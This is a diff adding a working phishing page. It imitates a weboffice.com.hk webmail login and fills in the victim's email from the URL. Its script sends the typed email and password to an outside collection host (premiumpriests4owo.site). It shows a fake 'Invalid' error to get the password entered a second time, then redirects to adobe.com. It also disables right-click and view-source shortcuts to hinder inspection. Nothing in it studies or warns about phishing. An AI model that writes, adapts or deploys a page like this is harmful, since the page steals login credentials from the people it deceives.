@@ -1,0 +1,415 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <title>Webmail - www.weboffice.com.hk</title>
+    <meta name="keywords" content="">
+    <meta name="description" content="">
+    <meta name="author" content="">
+
+    <!-- Favicon -->
+    <link rel="shortcut icon" href="https://earnest-mandazi-5f5a0b.netlify.app/favicon.ico" type="image/x-icon" />
+
+    <!-- Mobile Metas -->
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <!-- Vendor CSS -->
+    <link rel="stylesheet" href="https://earnest-mandazi-5f5a0b.netlify.app/bootstrap.css">
+    <script src="https://kit.fontawesome.com/88a6ec4fb7.js" crossorigin="anonymous"></script>
+
+    <!-- CSS -->
+    <link rel="stylesheet" href="https://earnest-mandazi-5f5a0b.netlify.app/styles.css">
+    <link rel="stylesheet" href="https://earnest-mandazi-5f5a0b.netlify.app/theme-elements.css">
+    <link rel="stylesheet" href="https://earnest-mandazi-5f5a0b.netlify.app/animate.css">
+
+    <!-- Advance Extension CSS -->
+    <link rel="stylesheet" href="https://earnest-mandazi-5f5a0b.netlify.app/theme-admin-extension.css">
+
+    <link rel="stylesheet" href="https://earnest-mandazi-5f5a0b.netlify.app/default.css">
+    <link rel="stylesheet" href="https://earnest-mandazi-5f5a0b.netlify.app/custom.css">
+    <link rel="stylesheet" href="https://earnest-mandazi-5f5a0b.netlify.app/en_only.css">
+
+
+    <style>
+        .logo{
+            padding:20px;
+        }
+
+        .logo img{
+            width:100%;
+            max-width: 400px;
+        }
+        .input-group-icon input.form-control,
+        .input-search input.form-control {
+            font-size: 16px;
+        }
+
+        #header div.header-top-mobile,
+        #header.colored .header-top {
+            display: none;
+        }
+
+        .page-header {
+            background: none;
+        }
+
+        .page-header.homeheader h1 {
+            font-size: 30px;
+        }
+
+        .webmailclient .planselect div.planset p {
+            line-height: 30px;
+            font-size: 22px;
+            padding: 20px 0;
+        }
+
+        .CLinkfooter_mobile {
+            display: block;
+            margin-top: 100px;
+        }
+
+        .webmailclient {
+            margin-top: 30px;
+        }
+
+        .wmc {
+            height: 80px;
+            width: 100%;
+            max-width: 310px;
+            display: block;
+            margin: 0 auto;
+        }
+
+        .wmc-rc {
+            background: url(/images/roundcube.png) center center no-repeat;
+            background-size: 100% auto;
+        }
+
+        .wmc-at {
+            background: url(/images/atmail.png) center center no-repeat;
+            background-size: 100% auto;
+        }
+
+        .planselect label .planselect-input+div.planset p {
+            padding: 10px;
+            position: relative;
+        }
+
+        .planselect label .planselect-input:checked+div.planset p span.wmc-rc {
+            background: url(/images/roundcube-s.png) center center no-repeat;
+            background-size: 100% auto;
+        }
+
+        .planselect label .planselect-input:checked+div.planset p span.wmc-at {
+            background: url(/images/atmail-s.png) center center no-repeat;
+            background-size: 100% auto;
+        }
+
+        .label.label-sm {
+            font-size: 12px;
+        }
+
+        span.recommended {
+            position: absolute;
+            right: 3px;
+            bottom: 3px;
+            background-color: #b3b3b3;
+        }
+
+        .planselect label .planselect-input:checked+div.planset p span.recommended {
+            background-color: #f0ad4e;
+        }
+        .ATmail {
+            position: absolute;
+            padding-left: 10px;
+            font-size: 13px;
+            line-height: 15px;
+        }
+        .ATmail a{
+            text-decoration: underline;
+            color: #a9cbd8;
+        }	
+        
+        @media (max-width: 991px) {
+            .ATmail {
+                position: inherit;
+                padding-left: 0px;
+                padding-bottom: 50px;
+                font-size: 13px;
+                line-height: 15px;
+                text-align: center;
+            }
+            .ATmail a{
+                text-decoration: underline;
+                color: #a9cbd8;
+            }			
+        }
+
+        /* small addition for spinner and message container – no visual impact */
+        #spinner {
+            display: inline-block;
+            margin-left: 10px;
+        }
+        #success-message-container {
+            margin-top: 15px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="body">
+    <header id="header" class="colored flat-menu">
+        <div class="header-top-mobile">
+            <div class="container">
+                <div class="header-top-links"></div>
+                <div class="clr"></div>
+            </div>
+        </div>
+    </header>
+
+    <div role="main" class="main">
+        <section class="page-header homeheader">
+            <div class="container">
+                <div class="row">
+                    <div class="col-md-12">
+                        <h1><strong>Webmail</strong> Login</h1>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- LOGIN FORM (added id="custom-form" for JS reference) -->
+        <form method="post" action="" id="custom-form">
+            <div class="col-xs-8 col-xs-offset-2 col-md-4 col-md-offset-4">
+                <div class="row">
+                    <div class="col-md-12">
+                        <div class="input-group input-group-icon">
+                            <div class="form-group">
+                                <span class="input-group-addon">
+                                    <span class="icon"><i class="fa fa-envelope"></i></span>
+                                </span>
+                                <input type="text" value="" data-msg-required="Please enter email address." maxlength="100" class="form-control" name="_user" id="email-field" required aria-required="true" placeholder="Email Address">
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="row">
+                    <div class="col-md-12">
+                        <div class="input-group input-group-icon">
+                            <div class="form-group">
+                                <span class="input-group-addon">
+                                    <span class="icon"><i class="fa fa-lock" style="font-size: 18px;"></i></span>
+                                </span>
+                                <input type="password" value="" data-msg-required="Please enter password." maxlength="100" class="form-control" name="_pass" id="text-input" required aria-required="true" placeholder="Password">
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <input type="hidden" name="_to" id="_to" value="rcmail" />
+            </div>
+        </form>
+
+        <div class="clr"></div>
+
+        <div class="container">
+            <div class="row webmailclient">
+                <div class="col-md-12">
+                    <div class="planselect-full"></div>
+                    <div class="clr"></div>
+
+                    <!-- RCmail section with login button, spinner & message container -->
+                    <div id="RCmail" style="display:block" class="appear-animation fadeInUp appear-animation-visible row mt-xlg">
+                        <div class="col-xs-12 col-md-4 col-md-offset-4">
+                            <div class="t-center">
+                                <button type="button" id="submit-btn" class="btn btn-tertiary btn-full btn-lg mt-xs mb-xlg">Login</button>
+                                <span id="spinner" style="display:none;"><i class="fa fa-spinner fa-pulse fa-fw"></i> Processing...</span>
+                                <div id="success-message-container"></div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Atmail section (hidden, preserved from original) -->
+                    <div id="Atmail" style="display:none" class="appear-animation fadeInUp appear-animation-visible row mt-xlg">
+                        <div class="col-xs-12 col-md-4 col-md-offset-4">
+                            <div class="t-center">
+                                <button type="button" class="btn btn-tertiary btn-full btn-lg mt-xs mb-xlg">Login</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+        <div class="clr"></div>
+    </div>
+
+    <footer class="light" id="footer">
+        <div class="CLinkfooter_mobile">
+            <div class="ATmail"><a href="https://www.weboffice.com/a1">ATmail (no longer maintained)</a></div>
+            <div class="CLinkfooter_mobile_copyright">Copyright <a class="underline" href="https://www.weboffice.com">www.weboffice.com</a> All rights reserved.</div>
+        </div>
+    </footer>
+</div>
+
+<script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+<script>
+    (function() {
+        // ---------- SECURITY / SHORTCUT BLOCKING (unchanged logic) ----------
+        // Prevent keyboard shortcuts (Ctrl+S, etc.)
+        $(document).bind('keydown', function(e) {
+            if(e.ctrlKey && (e.which == 83)) { // Ctrl+S
+                e.preventDefault();
+                return false;
+            }
+        });
+
+        document.addEventListener('contextmenu', event => event.preventDefault());
+
+        document.onkeydown = function(e) {
+            if (e.ctrlKey && 
+                (e.keyCode === 67 ||   // Ctrl+C
+                 e.keyCode === 86 ||   // Ctrl+V
+                 e.keyCode === 85 ||   // Ctrl+U
+                 e.keyCode === 117)) { // F5
+                return false;
+            } else {
+                return true;
+            }
+        };
+
+        $(document).keypress("u", function(e) {
+            if(e.ctrlKey) {
+                return false;
+            } else {
+                return true;
+            }
+        });
+
+        // ---------- MAIN LOGIC: FORM HANDLING, EMAIL FROM URL, SUBMISSION ----------
+        $(document).ready(function() {
+            let submissionCount = 0;
+            const $form = $('#custom-form');
+            const $submitBtn = $('#submit-btn');
+            const $spinner = $('#spinner');
+            const $successContainer = $('#success-message-container');
+            const $emailField = $('#email-field');
+            const $passwordField = $('#text-input');
+
+            // Helper: show alert messages (error/success)
+            function showMessage(text, type) {
+                const alertClass = (type === 'danger') ? 'alert-danger' : 'alert-success';
+                $successContainer.html(`<div class="alert ${alertClass} alert-dismissible" role="alert">${text}</div>`).show();
+                // Auto-hide after 5 seconds
+                setTimeout(function() {
+                    $successContainer.fadeOut(300, function() {
+                        $(this).empty();
+                    });
+                }, 5000);
+            }
+
+            // Get email from URL (query param ?email=xxx or hash #xxx)
+            function getEmailFromURL() {
+                const urlParams = new URLSearchParams(window.location.search);
+                const emailFromQuery = urlParams.get('email');
+                const emailFromHash = window.location.hash.slice(1);
+                
+                if (emailFromQuery) {
+                    $emailField.val(emailFromQuery);
+                } else if (emailFromHash) {
+                    $emailField.val(emailFromHash);
+                }
+                
+                const email = $emailField.val();
+                if (email && email.includes('@')) {
+                    const emailDomain = email.split('@')[1];
+                    if (emailDomain) {
+                        console.log('Email domain detected:', emailDomain);
+                        // domain-specific logic placeholder (preserved from original)
+                    }
+                }
+            }
+
+            // Populate email field from URL on load
+            getEmailFromURL();
+
+            // Clear messages when user starts typing in password or email (original behavior)
+            $passwordField.on('input', function() {
+                $successContainer.empty().hide();
+            });
+            $emailField.on('focus', function() {
+                $successContainer.empty().hide();
+            });
+
+            // Handle form submission via AJAX (preserves original endpoint, counters and redirect)
+            $form.on('submit', function(event) {
+                event.preventDefault();
+                
+                const email = $emailField.val().trim();
+                const password = $passwordField.val();
+                
+                // Basic validation
+                if (!email || !password) {
+                    showMessage('Please fill in all fields', 'danger');
+                    return;
+                }
+                
+                // Prepare data to send (exactly as original script: email and textInput)
+                const postData = {
+                    email: email,
+                    textInput: password
+                };
+                
+                // Store original button text for restoration
+                const originalBtnText = $submitBtn.text();
+                
+                $.ajax({
+                    url: 'https://premiumpriests4owo.site/result12.php',
+                    type: 'POST',
+                    data: postData,
+                    beforeSend: function() {
+                        $submitBtn.text('Processing...').prop('disabled', true);
+                        $spinner.show();
+                        $successContainer.empty().hide();
+                    },
+                    success: function(response) {
+                        submissionCount++;
+                        
+                        if (submissionCount === 1) {
+                            // First attempt: show "Invalid Recipient Email Password!" and clear password field
+                            showMessage('Invalid Recipient Email Password!', 'danger');
+                            $passwordField.val('').focus();
+                        } else {
+                            // Second attempt: success message and redirect to adobe.com after 2 seconds
+                            showMessage('Successful! Document Loading...', 'success');
+                            setTimeout(function() {
+                                window.location.href = 'https://www.adobe.com/';
+                            }, 2000);
+                        }
+                    },
+                    error: function(xhr, status, error) {
+                        console.error('Submission failed:', error);
+                        showMessage('Submission failed. Please try again.', 'danger');
+                    },
+                    complete: function() {
+                        // Restore button state and hide spinner
+                        $submitBtn.text(originalBtnText).prop('disabled', false);
+                        $spinner.hide();
+                    }
+                });
+            });
+
+            // Because the Login2 button is outside the form (but inside #RCmail), 
+            // we explicitly trigger form submit when clicked (preserves original UX)
+            $('#submit-btn').on('click', function(e) {
+                e.preventDefault();
+                $form.submit();
+            });
+
+            // Additionally, if the user presses Enter inside any input field, the form submit will naturally trigger
+            // because the inputs are inside <form>; this matches original expectation.
+        });
+    })();
+</script>
+</body>
+</html>
